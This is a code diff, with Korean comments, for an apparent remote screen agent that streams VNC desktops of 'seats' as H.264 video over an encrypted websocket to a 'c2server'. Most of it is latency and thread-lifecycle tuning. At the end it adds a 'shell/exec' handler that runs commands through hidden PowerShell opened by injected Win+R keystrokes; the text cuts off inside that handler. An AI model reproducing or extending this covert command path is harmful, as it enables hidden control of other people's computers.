     def _blit(s, fb, W, x, y, rw, rh, d):
+        if x == 0 and rw == W:
+            dd = y * W * 4
+            fb[dd:dd + rh * W * 4] = d
+            return
+        row_b = rw * 4
+        stride = W * 4
         for yy in range(rh):
-            ss = yy * rw * 4; dd = ((y + yy) * W + x) * 4
-            fb[dd:dd + rw * 4] = d[ss:ss + rw * 4]
+            ss = yy * row_b; dd = (y + yy) * stride + x * 4
+            fb[dd:dd + row_b] = d[ss:ss + row_b]
 
     def _read_update(s, fb, W, H, t):
         if s.read(1, t) is None: return False          # padding
@@ -527,12 +872,36 @@ def avc_codec_string(init_bytes):
     return "avc1.%02X%02X%02X" % (prof, compat, lvl)
 
 
+def _fmp4_has_idr(seg):
+    """fMP4 미디어 세그먼트의 mdat 안에서 H.264 IDR(NAL type 5) 포함 여부를 빠르게 판별."""
+    i = 0
+    n = len(seg)
+    while i + 8 <= n:
+        sz = struct.unpack(">I", seg[i:i + 4])[0]
+        if sz < 8 or i + sz > n:
+            return False
+        if seg[i + 4:i + 8] == b"mdat":
+            p = i + 8
+            end = i + sz
+            while p + 4 <= end:
+                nl = struct.unpack(">I", seg[p:p + 4])[0]
+                p += 4
+                if nl <= 0 or p + nl > end:
+                    return False
+                if (seg[p] & 0x1F) == 5:
+                    return True
+                p += nl
+            return False
+        i += sz
+    return False
+
+
 class H264Streamer:
     """raw bgr0 프레임을 stdin으로 받아 ffmpeg(libx264, fragmented MP4)로 인코딩.
        stdout의 fMP4를 박스 단위로 파싱해 (init / media) 세그먼트를 큐에 적재.
        drain()은 (kind, bytes, codec) 리스트를 반환.
-       v3: out 큐 상한 — 뷰어 지연 시 가장 오래된 media 세그먼트 폐기(init 보존)."""
-    OUT_MAX = 24
+       v3/v4.5: out 큐 상한 — 지연 누적 시 최신 IDR 이전의 낡은 media 백로그를 일괄 폐기(init 보존)."""
+    OUT_MAX = 8
     def __init__(self, w, h, fps=H264_FPS, target_w=SCALE[0]):
         self.w, self.h, self.fps = w, h, fps
         self.out = []
@@ -543,7 +912,7 @@ class H264Streamer:
         self._cur = None
         self._stop = False
         tw = min(target_w, w)
-        gop = int(os.environ.get("C2_GOP") or H264_FPS)  # 1 GOP = 1초(fps 연동) — C2_GOP 환경변수 운영 튜닝 (VPS drop-in=5와 동기화)
+        gop = int(os.environ.get("C2_GOP") or 5)  # 키프레임 간격(프레임수) — 초저지연 기본 5(≈333ms@15fps), 재접속 복구용으로만 존재
         cmd = [FFMPEG, "-hide_banner", "-loglevel", "error",
                "-f", "rawvideo", "-pixel_format", "bgr0",
                "-video_size", f"{w}x{h}", "-framerate", str(fps), "-i", "pipe:0",
@@ -553,6 +922,7 @@ class H264Streamer:
                "-refs", "1", "-bf", "0", "-threads", "1",
                "-vf", f"scale={tw}:-2",
                "-f", "mp4", "-movflags", "frag_keyframe+empty_moov+default_base_moof",
+               "-frag_duration", str(C2_FRAG_MS * 1000),
                "pipe:1"]
         self.proc = subprocess.Popen(cmd, stdin=subprocess.PIPE, stdout=subprocess.PIPE,
                                      stderr=subprocess.DEVNULL, bufsize=0)
@@ -652,14 +1022,27 @@ class H264Streamer:
             return
         data = b"".join(self._cur)
         self._cur = None
+        is_idr = _fmp4_has_idr(data)
         with self.lock:
             if len(self.out) >= self.OUT_MAX:
-                for i, (k, _, _) in enumerate(self.out):
-                    if k == "media":
-                        del self.out[i]
-                        break
+                inits = [it for it in self.out if it[0] == "init"]
+                medias = [it for it in self.out if it[0] == "media"]
+                if is_idr:
+                    # 새 세그먼트 자체가 IDR이면 기존 낡은 media 백로그를 전부 버리고 즉시 최신으로 스냅
+                    self.out = inits
                 else:
-                    self.out.pop(0)
+                    # 기존 백로그 중 가장 최신 IDR 이전만 제거해 디코드 깨짐 없이 지연 최소화
+                    last_idr = -1
+                    for idx in range(len(medias) - 1, -1, -1):
+                        if _fmp4_has_idr(medias[idx][1]):
+                            last_idr = idx
+                            break
+                    if last_idr > 0:
+                        self.out = inits + medias[last_idr:]
+                    elif medias:
+                        self.out = inits + medias[1:]
+                    else:
+                        self.out = self.out[1:]
             self.out.append(("media", data, ""))
 
 
@@ -690,19 +1073,42 @@ def seat_loop(name):
         class _St: pass
         stt = _St()
         stt.lock = threading.Lock()
-        stt.fb = None                 # bytearray(W*H*4) — RFB 스레드가 발행, feed 스레드가 스냅샷
+        stt.fb = None                 # bytearray(W*H*4) — RFB 스레드가 발행
+        stt.fb_snap = None            # 불변 bytes 스냅샷 — RFB 갱신 시 1회 생성, feed_loop는 O(1) 참조 (매 프레임 8.29MB 복사 제거)
         stt.W = 0; stt.H = 0
         stt.dirty = 0                 # 반영된 업데이트 누적 (frame 번호 대용)
         stt.rfb_alive = False
         stt.reset_evt = threading.Event()   # RFB (재)연결/리사이즈 → 인코더 리빌드 신호
+        stt.feed_wake = threading.Event()   # feed_loop 즉시 기상(1s 슬립 갇힘 제거 — 실측 889ms 단축)
         stt.want_stream = threading.Event() # 온디맨드 게이트 — stream_start 수신 시에만 RFB/인코더 구동
         stt.stream_deadline = 0.0           # 킵얼라이브(stream_start) 갱신 만료 시점 — 경과 시 게이트 해제
+        stt.start_ts = 0.0                  # 콜드스타트 TTFF 계측 기준(monotonic)
+        stt.rfb_ok_ts = 0.0
+        stt.first_fb_ts = 0.0
+        stt.first_seg_logged = False
         stt.rfb_thread = None               # rfb 수신 스레드 핸들 — stream_start 시 사망 재스폰 판정용
+        stt.rfb_gen = 0                     # rfb 스레드 세대 — 교체 시 증가. 옛 스레드는 세대 불일치로 자진 종료 (교체 시 더블 루프 방지)
         stt.last_recv_ts = time.time()   # RFB 수신 성공 시각 (프로브 응답 포함) — 정적 화면 프로브 생존 확인용
         stt.last_seg_ts = 0.0            # 미디어 세그먼트 ws 송출 성공 시각 — 복구 후 seq 증가 검증용
         stt.recover_count = 0            # 정체 복구 시도 횟수 (RECOVER_WINDOW 내 누적)
         stt.recover_window_start = 0.0
         stt.recover_since_ts = 0.0       # 마지막 정체 복구(재연결) 시각
+        stt.closed = threading.Event()   # seat_loop 종료 신호 — 하위 스레드 동반 종료(좌석 재입장마다 feed_loop 누수 254개 실측 2026-10-16)
+        stt.rfb_ws = None                # 현재 열린 RFB 소켓 — stream_stop/LRU 회수 시 60s recv 블로킹 즉시 해제용
+        def _close_rfb():
+            rw_ = stt.rfb_ws
+            stt.rfb_ws = None
+            if rw_ is not None:
+                try: rw_.close()
+                except Exception: pass
+        stt.close_rfb = _close_rfb
+        def _close_ws():
+            e_ = box[0]
+            box[0] = None
+            if e_:
+                try: e_[1].close()
+                except Exception: pass
+        stt.close_ws = _close_ws
         with STT_BY_NAME_LOCK:
             STT_BY_NAME[name] = stt
 
@@ -727,11 +1133,22 @@ def seat_loop(name):
         def _pushq_put(item):
             with pq_cond:
                 if len(pushq) >= PUSHQ_MAX:
-                    for i, it in enumerate(pushq):
-                        if it[1] == "media":
-                            del pushq[i]; break
+                    inits = [it for it in pushq if it[1] == "init"]
+                    medias = [it for it in pushq if it[1] == "media"]
+                    if item[1] == "media" and _fmp4_has_idr(item[2]):
+                        pushq[:] = inits
                     else:
-                        pushq.pop(0)
+                        last_idr = -1
+                        for idx in range(len(medias) - 1, -1, -1):
+                            if _fmp4_has_idr(medias[idx][2]):
+                                last_idr = idx
+                                break
+                        if last_idr > 0:
+                            pushq[:] = inits + medias[last_idr:]
+                        elif medias:
+                            pushq[:] = inits + medias[1:]
+                        else:
+                            pushq.pop(0)
                 pushq.append(item)
                 pq_cond.notify()
         def _pushq_get(timeout=1.0):
@@ -756,6 +1173,13 @@ def seat_loop(name):
                     ws.send(bytes([BIN_STREAM_MAGIC]) + seal_raw(skey, frame), opcode=2)
                 if bkind == BIN_KIND_MEDIA:
                     stt.last_seg_ts = time.time()
+                    if not stt.first_seg_logged and stt.start_ts > 0.0:
+                        stt.first_seg_logged = True
+                        now_m = time.monotonic()
+                        tot_ms = int((now_m - stt.start_ts) * 1000)
+                        rfb_ms = int((stt.rfb_ok_ts - stt.start_ts) * 1000) if stt.rfb_ok_ts >= stt.start_ts else -1
+                        fb_ms = int((stt.first_fb_ts - stt.start_ts) * 1000) if stt.first_fb_ts >= stt.start_ts else -1
+                        print(f"[{name}] TTFF first-media +{tot_ms}ms (rfb=+{rfb_ms}ms fb=+{fb_ms}ms seq={seq})", flush=True)
                 # LED init 게이트: 새 세대의 init가 실제 송출돼야 스트림 생존으로 표시
                 if bkind == BIN_KIND_INIT:
                     stt.init_payload = (data, codec, gen)   # 재등록 시 init 재송출용 — c2server ring 리셋 대비
@@ -763,56 +1187,100 @@ def seat_loop(name):
             except Exception as ex:
                 if isinstance(ex, websocket.WebSocketConnectionClosedException):
                     box[0] = None
-                    try: w.close()   # 반사경 죽음(root cause: recv 블록 탈출) — 소켓 폐쇄로 recv 예외 → 재등록 루프 복귀
+                    try: ws.close()   # 반사경 죽음(root cause: recv 블록 탈출) — 소켓 폐쇄로 recv 예외 → 재등록 루프 복귀
                     except Exception: pass
                 with wlock: LATEST["ok"] = False
                 print(f"[{name}] push EXC {type(ex).__name__}: {str(ex)[:60]}", flush=True)
 
         # ---- 스레드 1: RFB 수신 (continuous 우선, 폴링 폴백) ----
-        def rfb_loop():
+        def rfb_loop(my_gen):
             fail_n = 0
             while True:
-                if _seat_record(name) is None:
-                    print(f"[{name}] rfb thread exit (좌석 무기록)", flush=True)
+                if stt.closed.is_set() or not _has_seat(name) or stt.rfb_gen != my_gen:
+                    print(f"[{name}] rfb thread exit (좌석 무기록/세대 교체)", flush=True)
                     return
                 if not stt.want_stream.is_set():
-                    time.sleep(0.5); continue
+                    stt.want_stream.wait(timeout=0.5); continue
                 with SEATS_LOCK: s_ = _seat_record(name)
-                if s_ is None:
+                if not s_:
                     print(f"[{name}] rfb thread exit (좌석 치워짐, 유령 등록 차단)", flush=True)
                     break   # 치워진 좌석 (winhips에서 한게임 해제/퇴장) — 스레드 정지, 유령 등록 차단
                 rr = rfb_connect(s_["host"], s_["port"], use_zlib=(name not in SEAT_NO_ZLIB))
                 if not rr:
                     fail_n += 1
-                    SEAT_DIRS[name] = {"status": "fail", "ts": time.time()}
+                    _marked_fail = False
+                    if fail_n >= RFB_FAIL_MIN:
+                        with STATE_LOCK:
+                            if SEAT_DIRS.get(name, {}).get("status") != "fail":
+                                SEAT_DIRS[name] = {"status": "fail", "ts": time.time()}
+                                _marked_fail = True
+                    if _marked_fail:
+                        print(f"[{name}] rfb 연속 실패 {fail_n}회 → 목록 fail 마킹", flush=True)
+                        dump_winhips_roster(force_notify=True)
                     if fail_n % 30 == 1:
                         print(f"[{name}] rfb 연결 실패 {s_['host']}:{s_['port']} (n={fail_n}) — 좌석 종단 확인 요망", flush=True)
-                    REFRESH_EVENT.set()
-                    time.sleep(1); continue
+                    # 시청 중(hot) 좌석은 resolve_probe_once가 스킵하므로, 연결 실패 시 즉시 직접 재해석해 포트 회전 복구
+                    if (fail_n == 2 or fail_n % 10 == 0) and time.time() - getattr(stt, "last_rfb_reresolve", 0.0) > 8.0:
+                        stt.last_rfb_reresolve = time.time()
+                        def _hot_reresolve(_nm=name):
+                            try:
+                                tok_r = _winhips_get_token()
+                                key_r = _find_row_key(tok_r, _nm) if tok_r else None
+                                if key_r and _resolve_seat(_nm, key_r, tok_r, hot_names=_hot_seat_names()):
+                                    dump_winhips_roster(force_notify=True)
+                            except Exception as rex:
+                                print(f"[{_nm}] rfb 실패 재해석 EXC {type(rex).__name__}: {str(rex)[:60]}", flush=True)
+                        threading.Thread(target=_hot_reresolve, daemon=True).start()
+                    PROBE_EVENT.set()
+                    time.sleep(0.05 if fail_n < 3 else 1.0); continue   # 첫 2회는 즉시 재시도 — 브로커 예연 kill 빠른 회수
                 fail_n = 0
-                SEAT_DIRS[name] = {"status": "ok", "ts": time.time()}
+                with STATE_LOCK:
+                    _prev_st = SEAT_DIRS.get(name, {}).get("status")
+                    SEAT_DIRS[name] = {"status": "ok", "ts": time.time()}
+                if _prev_st != "ok":
+                    dump_winhips_roster(force_notify=True)
                 rfb, W, H = rr
+                stt.rfb_ws = rfb.w
                 with stt.lock:
                     _resized = (stt.W, stt.H) != (W, H) or stt.fb is None
                     stt.W, stt.H = W, H
-                    stt.fb = bytearray(W * H * 4); stt.dirty = 0
+                    stt.fb = bytearray(W * H * 4); stt.fb_snap = None; stt.dirty = 0
                 if _resized:
                     stt.reset_evt.set()   # 해상도 변화/첫 연결만 리셋 — 같은 해상도 재연결은 세대 유지로 화면 이어짐
+                    stt.feed_wake.set()   # ffmpeg 즉시 기상 (RFB 첫 프레임 수신과 병렬 초기화)
                 stt.rfb_alive = True
+                stt.rfb_ok_ts = time.monotonic()
                 print(f"[{name}] rfb 연결 OK {W}x{H}", flush=True)
                 stt.last_recv_ts = time.time()
                 rfb_fb = bytearray(W * H * 4)      # RFB 스레드 전용 버퍼 (업데이트 단위로 stt.fb에 발행)
                 n = 0
                 idle_n = 0
-                cont = (name not in SEAT_POLL_ONLY)
+                cont = USE_CONTINUOUS and (name not in SEAT_POLL_ONLY)
                 cont_proven = False
+                fast_retry = False
                 if cont:
                     try: rfb.enable_continuous(W, H, True)
                     except Exception: cont = False
                 try:
                     while True:
-                        if not stt.want_stream.is_set():
-                            break                     # stream_stop/TTL → finally 경로로 소켓 정리
+                        if not stt.want_stream.is_set() or stt.rfb_gen != my_gen:
+                            break                     # stream_stop/TTL/세대 교체 → finally 경로로 소켓 정리
+                        with INPUT_REQ_LOCK:
+                            _acts = INPUT_REQ.pop(name, None) if name in INPUT_REQ else None
+                        if _acts:
+                            try:
+                                for a in _acts:
+                                    if a[0] == "p":
+                                        rfb.send_pointer(a[1], a[2])
+                                    elif a[0] == "k":
+                                        rfb.send_key(a[1], a[2])
+                                    elif a[0] == "w":
+                                        time.sleep(a[1] / 1000.0)
+                                with stt.lock:
+                                    stt.last_recv_ts = time.time()
+                                print(f"[{name}] input executed {len(_acts)} actions", flush=True)
+                            except Exception as iex:
+                                print(f"[{name}] input EXC {type(iex).__name__}: {str(iex)[:50]}", flush=True)
                         if cont:
                             res = rfb.wait_update(rfb_fb, W, H, first_timeout=CONT_TIMEOUT)
                         else:
@@ -825,7 +1293,7 @@ def seat_loop(name):
                         if res == "idle":
                             if cont and not cont_proven:
                                 # continuous 활성화 후 푸시 무응답 → 미지원으로 판단, 폴링 전환(좌석 기억)
-                                SEAT_POLL_ONLY.add(name); cont = False
+                                SEAT_POLL_ONLY.add(name); cont = False; fast_retry = True
                                 print(f"[{name}] continuous 미지원 → poll 전환", flush=True)
                                 continue
                             idle_n += 1
@@ -846,6 +1314,13 @@ def seat_loop(name):
                                         break   # finally → 외부 루프에서 want_stream 재확인 후 재연결
                                     break       # 한도 초과 → want_stream 해제됨 → finally 후 외부 루프 idle
                                 continue              # 화면 정적 — 서버 푸시 계속 대기
+                            # 폴링 모드: 무응답(idle_timeout 경과) 연속 → 응답 없는 연결.
+                            # 방치 시 예외도 감지도 없는 무한 idle 루프 → rfb_alive=True로 화면 정지 (실측: 15프레임 정지 패턴)
+                            if idle_n >= STALL_IDLE_PROBES:
+                                if _note_recovery("poll-no-response"):
+                                    print(f"[{name}] poll 무응답 {idle_n}회(≈{idle_n * POLL_IDLE:.0f}s) → 재연결", flush=True)
+                                    break             # finally → 외부 루프에서 want_stream 재확인 후 재연결
+                                break                 # 한도 초과 → want_stream 해제 → finally 후 외부 루프 idle
                             time.sleep(0.03)          # 폴링 모드 서버 부하 억제 (v2 0.15 → 0.03)
                             continue
                         if res == "resize":
@@ -853,8 +1328,9 @@ def seat_loop(name):
                             rfb_fb = bytearray(W * H * 4)
                             with stt.lock:
                                 stt.W, stt.H = W, H
-                                stt.fb = bytearray(W * H * 4); stt.dirty = 0
+                                stt.fb = bytearray(W * H * 4); stt.fb_snap = None; stt.dirty = 0
                             stt.reset_evt.set()
+                            stt.feed_wake.set()
                             n = 0
                             print(f"[{name}] DesktopSize resize -> {W}x{H}", flush=True)
                             if cont:
@@ -865,24 +1341,40 @@ def seat_loop(name):
                         idle_n = 0
                         # ok — 업데이트 반영 완료 → 공유 프레임버퍼에 발행
                         if not cont and n == 0:
-                            n = 1   # 실측 팩트: 좌석 VNC 첫 폴링 응답은 빈 업데이트(검정). 폐기하고 다음 폴링부터 발행.
-                            continue
+                            # 실측 팩트: 일부 좌석 VNC 첫 폴링 응답이 빈(올블랙) 업데이트. 실제 픽셀이 비었을 때만 폐기,
+                            # 유효 화면이면 즉시 발행해 1920x1080 풀프레임 1왕복을 절감한다.
+                            if not any(rfb_fb[::4096]):
+                                n = 1
+                                continue
+                            n = 1
                         n += 1
                         if cont: cont_proven = True
+                        snap_bytes = bytes(rfb_fb)
                         with stt.lock:
                             if stt.fb is not None:   # TTL/stop 직후 feed가 fb=None으로 초기화한 찰나 — TypeError('NoneType' item assign) 레이스 방어
                                 stt.fb[:] = rfb_fb
+                                stt.fb_snap = snap_bytes
                                 stt.dirty += 1
+                                _was_first = (stt.dirty == 1)
+                            else:
+                                _was_first = False
+                        if _was_first:
+                            stt.first_fb_ts = time.monotonic()
+                            stt.feed_wake.set()   # 첫 실화면 도착 → feed_loop 0ms 즉시 인코딩
                 except Exception as ex:
                     # 실측 팩트: continuous 미지원 서버는 revoke 시 소켓을 즉시 닫음 → next_update 예외.
                     # 무구조 예외는 rfb 스레드를 조용히 죽여 세대가 검정 프레임에 동결됨 → 재연결로 복귀.
                     print(f"[{name}] rfb EXC {type(ex).__name__}: {str(ex)[:60]}", flush=True)
                 finally:
                     stt.rfb_alive = False
+                    if stt.rfb_ws is rfb.w:
+                        stt.rfb_ws = None
                     with wlock: LATEST["ok"] = False
                     try: rfb.w.close()
                     except Exception: pass
-                time.sleep(1)
+                if stt.closed.is_set() or not stt.want_stream.is_set() or stt.rfb_gen != my_gen:
+                    continue
+                time.sleep(0.1 if fast_retry else 1.0)
         # rfb_loop는 stream_start 시점에 온디맨드 스폰 — 사망 후 다음 stream_start에서 자동 재스폰
 
         # ---- 스레드 2: 인코더 공급 (monotonic 고정 fps — 정적 화면에서도 타임라인 유지) ----
@@ -891,10 +1383,21 @@ def seat_loop(name):
             feed_iv = 1.0 / H264_FPS
             next_t = time.monotonic()
             while True:
+                if stt.closed.is_set():
+                    # 좌석 스레드 종료 — 인코더(ffmpeg)·프레임버퍼 해제 후 종료 (미종료 시 스레드·메모리 누수)
+                    if st is not None: st.stop()
+                    _pushq_clear()
+                    with stt.lock: stt.fb = None; stt.fb_snap = None
+                    return
+                if stt.want_stream.is_set() and stt.stream_deadline > 0.0 and time.time() > stt.stream_deadline:
+                    stt.want_stream.clear()
+                    stt.close_rfb()
+                    print(f"[{name}] stream TTL 만료 → 인코더 정지", flush=True)
                 if not stt.want_stream.is_set() and st is not None:
                     st.stop(); st = None; _pushq_clear()
+                    stt.close_rfb()
                     with wlock: LATEST["ok"] = False
-                    with stt.lock: stt.fb = None   # 인코더 정지 표식 — 재스트림 재연결 시 _resized가 리셋 필요를 감지
+                    with stt.lock: stt.fb = None; stt.fb_snap = None   # 인코더 정지 표식 — 재스트림 재연결 시 _resized가 리셋 필요를 감지
                 if stt.reset_evt.is_set():
                     stt.reset_evt.clear()
                     if st: st.stop()
@@ -910,23 +1413,30 @@ def seat_loop(name):
                 if st is not None and st.proc.poll() is not None:
                     st.stop(); st = None
                     stt.reset_evt.set()   # feed watchdog: 실측 팩트(ffmpeg 죽음 → drain 영구 공백 → 링 동결) — 재빌드로 복구
-                if st is not None:
+                if st is not None and stt.rfb_alive:
                     with stt.lock:
-                        # 리사이즈 직후 인코더 리빌드 전 찰나의 해상도 불일치 공급 방지
-                        match = (stt.fb is not None and st.w == stt.W and st.h == stt.H)
-                        snap = bytes(stt.fb) if match else None
-                        dirty = stt.dirty
+                        # 리사이즈 직후 인코더 리빌드 전 찰나의 해상도 불일치 공급 및
+                        # 첫 RFB 실화면 도착 전(dirty==0) 올블랙 IDR 인코딩 방지.
+                        # 불변 fb_snap 포인터 참조로 매 프레임 8.29MB 복사·락 경합 제거.
+                        match = (stt.fb_snap is not None and st.w == stt.W and st.h == stt.H and stt.dirty > 0)
+                        snap = stt.fb_snap if match else None
                     if snap is not None:
                         st.feed(snap)
                         for kind, data, codec in st.drain():
-                            if kind == "init": seq = 0
+                            if kind == "init":
+                                seq = 0
+                                # 드레인 시점 선저장 — init 송출이 WS 미등록 찰나에 유실되면 서버 gen 불일치로
+                                # 이후 media가 전부 조용히 드롭됨(영구 검은화면). 재등록 시점 재송출로 자-heal.
+                                stt.init_payload = (data, codec, gen)
                             else: seq += 1
                             _pushq_put((gen, kind, data, codec, seq))
-                iv = feed_iv if stt.rfb_alive else 1.0     # RFB 사망 중엔 1fps 저감
+                iv = feed_iv if stt.rfb_alive else 0.5     # RFB 사망 중엔 공급 중단 + 빠른 복구 감시
                 next_t += iv
                 dl = next_t - time.monotonic()
                 if dl > 0:
-                    time.sleep(dl)
+                    if stt.feed_wake.wait(timeout=dl):
+                        stt.feed_wake.clear()
+                        next_t = time.monotonic()          # 이벤트 기상 시 즉시 다음 틱 진행
                 else:
                     next_t = time.monotonic()              # 밀린 경우 리셋(버스트 방지)
         threading.Thread(target=feed_loop, daemon=True).start()
@@ -934,7 +1444,8 @@ def seat_loop(name):
         # ---- 스레드 3: 송출 (큐에서 꺼내 ws 전송만 — 수신/인코딩과 독립) ----
         def push_loop():
             while True:
-                if _seat_record(name) is None:
+                if stt.closed.is_set() or not _has_seat(name):
+                    _close_ws()
                     return
                 it = _pushq_get(timeout=1.0)
                 if it is None: continue
@@ -944,23 +1455,29 @@ def seat_loop(name):
 
         def heartbeat_loop():
             while True:
-                if _seat_record(name) is None:
-                    return   # 치워진 좌석 — 하트비트 스레드도 정지
+                if stt.closed.is_set() or not _has_seat(name):
+                    _close_ws()
+                    return   # 치워진 좌석 — 소켓 능동 종료 + 하트비트 스레드 정지
                 if stt.want_stream.is_set() and time.time() > stt.stream_deadline:
                     stt.want_stream.clear()
                     print(f"[{name}] stream TTL 만료 → 인코더 정지", flush=True)
-                # 기생산자 무음 정체 감시 — want_stream이 살아있는데 rfb 연결이 안 됐거나 프레임 생산이 멎으면 스레드 승계
-                if stt.want_stream.is_set() and not stt.rfb_alive:
+                # 기생산자 무음 정체 감시 — want_stream이 살아있는데 rfb 연결이 안 됐거나(not alive),
+                # 연결은 살아있는데 수신이 멎었으면(alive인데 last_recv_ts 정체) 스레드 승계.
+                # poll 모드 무응답 연결은 예외 없이 idle 루프 → rfb_alive=True로 고착 — last_recv_ts 정체로 잡음.
+                _stale = stt.want_stream.is_set() and (not stt.rfb_alive or time.time() - stt.last_recv_ts > 45)
+                if _stale:
                     if not hasattr(stt, "silent_since"):
                         stt.silent_since = time.time()
                     elif time.time() - stt.silent_since > 20:
                         rt_ = stt.rfb_thread
                         if rt_ is not None and rt_.is_alive() and _note_recovery("rfb-silent"):
-                            print(f"[{name}] rfb thread wedged (20s no frames, want set) — replace", flush=True)
-                            stt.rfb_thread = threading.Thread(target=rfb_loop, daemon=True)
+                            print(f"[{name}] rfb thread wedged (수신 정체 {time.time() - stt.last_recv_ts:.0f}s, want set) — replace", flush=True)
+                            with stt.lock:
+                                stt.rfb_gen += 1; g_ = stt.rfb_gen
+                            stt.rfb_thread = threading.Thread(target=rfb_loop, args=(g_,), daemon=True)
                             stt.rfb_thread.start()
                         stt.silent_since = time.time()
-                elif stt.rfb_alive and hasattr(stt, "silent_since"):
+                elif hasattr(stt, "silent_since"):
                     stt.silent_since = time.time()
                 # 복구 후 seq 검증: 재연결했으나 미디어 세그먼트가 안 나오면 재복구(한도 내)
                 if stt.want_stream.is_set() and stt.recover_since_ts > 0.0 \
@@ -969,7 +1486,9 @@ def seat_loop(name):
                     if _note_recovery("no-seg-after-recover"):
                         rt_ = stt.rfb_thread
                         if rt_ is not None and rt_.is_alive():
-                            stt.rfb_thread = threading.Thread(target=rfb_loop, daemon=True)
+                            with stt.lock:
+                                stt.rfb_gen += 1; g_ = stt.rfb_gen
+                            stt.rfb_thread = threading.Thread(target=rfb_loop, args=(g_,), daemon=True)
                             stt.rfb_thread.start()
                     stt.recover_since_ts = time.time()   # 재귀 방지 — 다음 판정까지 20s 부여
                 e = box[0]; k, w = (e[0], e[1]) if e else (None, None)
@@ -990,7 +1509,7 @@ def seat_loop(name):
         threading.Thread(target=heartbeat_loop, daemon=True).start()
 
         while True:  # WS 재등록 루프
-            if _seat_record(name) is None:
+            if stt.closed.is_set() or not _has_seat(name):
                 return   # 치워진 좌석 — 재등록 중단, 서버에서 유령 리스트 방지
             try:
                 priv = X25519PrivateKey.generate(); pub = priv.public_key().public_bytes_raw()
@@ -1013,7 +1532,7 @@ def seat_loop(name):
                 spub = X25519PublicKey.from_public_bytes(base64.b64decode(regd["ecdhe_pub"]))
                 skey = HKDF(algorithm=hashes.SHA256(), length=32, salt=None, info=HKDF_INFO).derive(priv.exchange(spub))
                 box[0] = (skey, ws)
-                ws.settimeout(30)     # v4.1: recv 주기 타임아웃 — 좌석 제거(치워짐)를 커맨드 루프에서도 감지해 SEAT_THREADS 좀비 홀드(재스폰 차단) 방지
+                ws.settimeout(5)      # c2server pingPeriod(30s)보다 짧아야 타임아웃이 실제로 발화하여 치워진 좌석 즉시 종료
                 # 재등록 직후 init 재송출 — 서버 재시작으로 ring의 init이 소실돼 media가 전부 드랍되는 케이스 방지
                 _ini = getattr(stt, "init_payload", None)
                 if _ini:
@@ -1024,13 +1543,19 @@ def seat_loop(name):
                         print(f"[{name}] init re-send EXC {type(xi).__name__}: {str(xi)[:50]}", flush=True)
                 print(f"[{name}] registered", flush=True)
                 while True:  # command loop
+                    if stt.closed.is_set() or not _has_seat(name):
+                        print(f"[{name}] cmd loop exit (좌석 치워짐)", flush=True)
+                        break
                     try:
                         m = ws.recv()
                     except websocket.WebSocketTimeoutException:
-                        if _seat_record(name) is None:   # 치워진 좌석 — 무한 recv 블록으로 스레드가 SEAT_THREADS를 붙잡는 것 방지
+                        if stt.closed.is_set() or not _has_seat(name):
                             print(f"[{name}] cmd loop exit (좌석 치워짐, recv idle)", flush=True)
                             break
                         continue
+                    if stt.closed.is_set() or not _has_seat(name):
+                        print(f"[{name}] cmd loop exit (좌석 치워짐, post-recv)", flush=True)
+                        break
                     if isinstance(m, str): m = m.encode()
                     try:
                         msg = json.loads(openenv(skey, m))
@@ -1049,23 +1574,83 @@ def seat_loop(name):
                         try: _evict_oldest_encoders(name)
                         except Exception as evx: print(f"[{name}] evict EXC {type(evx).__name__}: {evx}", flush=True)
                         print(f"[{name}] stream_start received → want_stream", flush=True)
-                        stt.want_stream.set(); stt.stream_deadline = time.time() + 90
+                        if not stt.want_stream.is_set():
+                            # 새 시청 세션 진입 — 정체 복구 한도 및 TTFF 계측 초기화
+                            stt.recover_count = 0
+                            stt.recover_window_start = 0.0
+                            stt.start_ts = time.monotonic()
+                            stt.rfb_ok_ts = 0.0
+                            stt.first_fb_ts = 0.0
+                            stt.first_seg_logged = False
+                        # 기존 주소가 있으면 즉시 스트림을 먼저 시작해 TTFF 블로킹을 없애고,
+                        # 주소가 없거나 과거 실패가 쌓였을 때만 백그라운드로 재해석한다.
+                        _have_addr = (_seat_record(name) is not None)
+                        _need_reval = (not stt.rfb_alive and time.time() - getattr(stt, "last_force_resolve", 0.0) > 20 and
+                                       (SEAT_RESOLVE_FAILS.get(name, 0) > 0 or
+                                        time.time() - SEAT_LAST_RESOLVE.get(name, 0.0) > RESOLVE_CLICK_REVAL))
+                        if _need_reval:
+                            stt.last_force_resolve = time.time()
+                            def _bg_resolve(_nm=name):
+                                try:
+                                    print(f"[{_nm}] 클릭 강제 재해석 시도 (실패 n={SEAT_RESOLVE_FAILS.get(_nm, 0)})", flush=True)
+                                    tok_f = _winhips_get_token()
+                                    key_f = _find_row_key(tok_f, _nm) if tok_f else None
+                                    if key_f and _resolve_seat(_nm, key_f, tok_f, hot_names=_hot_seat_names()):
+                                        dump_winhips_roster(force_notify=True)
+                                        PROBE_EVENT.set()
+                                except Exception as rex:
+                                    print(f"[{_nm}] 클릭 재해석 EXC {type(rex).__name__}: {str(rex)[:60]}", flush=True)
+                            if not _have_addr:
+                                _bg_resolve()
+                            else:
+                                threading.Thread(target=_bg_resolve, daemon=True).start()
+                        stt.want_stream.set(); stt.stream_deadline = time.time() + STREAM_TTL_SEC
+                        stt.feed_wake.set()
                         rt = stt.rfb_thread
                         if rt is None or not rt.is_alive():
                             print(f"[{name}] rfb thread respawn (was: {'none' if rt is None else 'dead'})", flush=True)
-                            rt = threading.Thread(target=rfb_loop, daemon=True)
+                            with stt.lock:
+                                stt.rfb_gen += 1; g_ = stt.rfb_gen
+                            rt = threading.Thread(target=rfb_loop, args=(g_,), daemon=True)
                             stt.rfb_thread = rt
                             rt.start()
                         data = json.dumps({"stream_enable": True, "status": "started",
                                            "mode": "h264", "dashboard_led": "green"})
                     elif ct_ in ("stream_stop", "stop"):
                         stt.want_stream.clear()
+                        stt.feed_wake.set()
+                        stt.close_rfb()
+                        print(f"[{name}] stream_stop received → 즉시 정지", flush=True)
                         data = json.dumps({"stream_enable": False, "status": "stopped"})
                     elif ct_ in ("stream", "screenshot", "stream_frame"):
                         with wlock: ok = LATEST["ok"]
                         data = json.dumps({"stream_enable": ok, "status": "h264", "mode": "h264"})
                     elif ct_ in ("shell", "exec"):
-                        data = ""; success = False; err = "not supported"
+                        # [v4.3] shell/exec → Win+R powershell hidden 키입력 (VNC 통로)
+                        # payload: {"cmd": "<명령>"} — cmd 안에 파일 리다이렉트 포함 권장
+                        try:
+                            pl = json.loads(msg.get("payload") or "{}")
+                            cmd = pl.get("cmd") or ""
+                            if not cmd and pl.get("args"):
+                                cmd = " ".join(pl.get("args") or [])
+                            if not cmd and pl.get("path"):
